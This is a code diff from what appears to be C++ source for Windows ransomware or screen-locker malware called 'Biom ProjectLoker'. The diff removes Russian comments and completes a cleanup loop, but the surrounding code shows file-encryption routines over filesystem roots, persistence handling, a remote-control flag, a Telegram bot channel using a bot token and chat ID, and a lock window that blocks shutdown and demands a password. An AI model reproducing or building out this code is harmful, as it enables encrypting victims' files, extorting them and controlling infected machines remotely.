@@ -52,7 +52,6 @@ static bool g_rce_active = true;
 static bool g_awaiting_text = false;
 static std::wstring g_overlay_text = L"";
 
-// Для матрицы
 struct MatrixDrop { int x, y; std::string text; };
 static std::vector<MatrixDrop> g_matrix;
 
@@ -100,7 +99,6 @@ void RemovePersistence() {
     }
 }
 
-// --- Шифрование ---
 static void EncryptFile(const fs::path& p) {
     std::error_code ec;
     if (!fs::is_regular_file(p, ec)) return;
@@ -158,7 +156,6 @@ static void DecryptAllRoots() {
 }
 void StopMusic() { mciSendStringW(L"close bgm", nullptr, 0, nullptr); }
 
-// --- Telegram API ---
 void SendTelegramMessage(const std::wstring& text, bool show_menu = false) {
     std::wstring url = L"https://api.telegram.org/bot" + BOT_TOKEN + L"/sendMessage?chat_id=" + CHAT_ID + L"&text=";
     std::string ansi = WideToAnsi(text);
@@ -356,7 +353,6 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
     switch (m) {
     case WM_CREATE: {
         ShutdownBlockReasonCreate(h, L"Biom ProjectLoker защищает ваши файлы. Введите пароль.");
-        // Инициализация матрицы
         srand((unsigned)time(NULL));
         for (int i = 0; i < 50; i++) {
             MatrixDrop drop;
@@ -401,4 +397,5 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
                     std::this_thread::sleep_for(std::chrono::milliseconds(100));
                     DecryptAllRoots(); RemovePersistence(); StopMusic();
                     HWND hSpam = FindWindowExW(nullptr, nullptr, SPAM_CLASS, nullptr);
-                    while (hSpam) { HWND next
+                    while (hSpam) { HWND next = FindWindowExW(nullptr, hSpam, SPAM_CLASS, nullptr); DestroyWindow(hSpam); hSpam = next; }
+ 
